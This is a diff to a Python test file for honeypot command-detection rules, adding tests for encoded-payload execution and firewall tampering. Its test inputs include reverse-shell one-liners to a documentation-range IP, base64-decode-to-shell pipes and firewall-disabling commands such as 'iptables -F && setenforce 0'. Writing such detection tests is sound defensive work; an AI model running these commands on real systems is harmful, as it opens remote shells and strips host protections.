@@ -22,6 +22,8 @@ EXPECTED = {
     "mirai_telnet": {"01_ssh_bruteforce", "04_success_after_bruteforce", "02_download_command", "03_tmp_execution",
                      "08_busybox_probe"},
     "reverse_shell": {"13_reverse_shell"},
+    "encoded_dropper": {"09_clear_history", "14_encoded_execution"},
+    "defense_tampering": {"15_firewall_tampering"},
 }
 
 
@@ -144,3 +146,30 @@ def test_reverse_shell_detection():
     assert reverse_shell(cmd("bash -i >& /dev/tcp/198.51.100.9/4444 0>&1"))
     assert reverse_shell(cmd("nc -e /bin/sh 198.51.100.9 4444"))
     assert reverse_shell(cmd("ls -la")) == []
+
+
+def test_encoded_execution_detection():
+    from detections.local_rules import encoded_execution
+
+    def cmd(text):
+        return [{"eventid": "cowrie.command.input", "src_ip": "203.0.113.9", "session": "s", "input": text,
+                 "TimeGenerated": "2026-09-01T10:00:00.000000Z"}]
+
+    assert encoded_execution(cmd("echo aWQ= | base64 -d | sh"))
+    assert encoded_execution(cmd("echo aWQ= | base64 --decode | bash"))
+    assert encoded_execution(cmd("openssl enc -d -aes-256-cbc -in /tmp/p"))
+    assert encoded_execution(cmd("xxd -r -p /tmp/hex > /tmp/bin"))
+    assert encoded_execution(cmd("base64 /etc/hostname")) == []  # encoding output is not decoding a payload
+
+
+def test_firewall_tampering_detection():
+    from detections.local_rules import firewall_tampering
+
+    def cmd(text):
+        return [{"eventid": "cowrie.command.input", "src_ip": "203.0.113.9", "session": "s", "input": text,
+                 "TimeGenerated": "2026-09-01T10:00:00.000000Z"}]
+
+    assert firewall_tampering(cmd("ufw disable"))
+    assert firewall_tampering(cmd("iptables -F && setenforce 0"))
+    assert firewall_tampering(cmd("systemctl stop firewalld"))
+    assert firewall_tampering(cmd("iptables -L -n")) == []  # listing firewall rules is recon, not tampering
